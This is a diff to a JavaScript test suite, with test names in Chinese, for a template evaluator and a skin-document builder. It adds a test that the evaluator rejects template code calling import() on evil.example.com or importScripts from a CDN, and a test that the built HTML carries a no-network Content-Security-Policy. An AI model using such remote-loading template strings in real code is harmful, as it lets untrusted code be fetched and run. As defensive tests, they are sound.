@@ -61,6 +61,13 @@ describe('模板求值', () => {
       .toThrow(/slotModel 必须是/);
     expect(() => evaluateTemplate('42')).toThrow(/求值出一个对象/);
   });
+
+  it('AC-禁动态加载：import() / importScripts 的模板码一律拒（CSP 拦不住这条路）', () => {
+    expect(() => evaluateTemplate("({ slotModel: 'list', layout: function(){ return import('https://evil.example.com/x.js'); }, skin: function(){ return ''; } })"))
+      .toThrow(/不允许动态加载外部模块/);
+    expect(() => evaluateTemplate("({ slotModel: 'list', layout: function(){ importScripts('//cdn.example.com/a.js'); }, skin: function(){ return ''; } })"))
+      .toThrow(/不允许动态加载外部模块/);
+  });
 });
 
 describe('槽位拍平', () => {
@@ -177,6 +184,16 @@ describe('皮肤文档', () => {
     expect(doc).not.toContain('<script>');
     expect(doc).not.toContain('canvas-no-dashes');
     expect(doc).toContain('<svg></svg>');
+  });
+
+  it('AC-禁网：皮肤文档是完整 HTML，head 里带禁网 CSP', () => {
+    const doc = buildSkinDoc({ skinHtml: '<svg></svg>', size: { w: 400, h: 300 } });
+
+    expect(doc.startsWith('<!doctype html><html><head>')).toBe(true);
+    expect(doc).toContain('<meta http-equiv="Content-Security-Policy"');
+    expect(doc).toContain("default-src 'none'");
+    expect(doc).toContain('img-src data:');
+    expect(doc).toContain('</body></html>');
   });
 
   it('AC-拼装：外衣钉在 placement 左上角，有图例时文档加宽 240', () => {
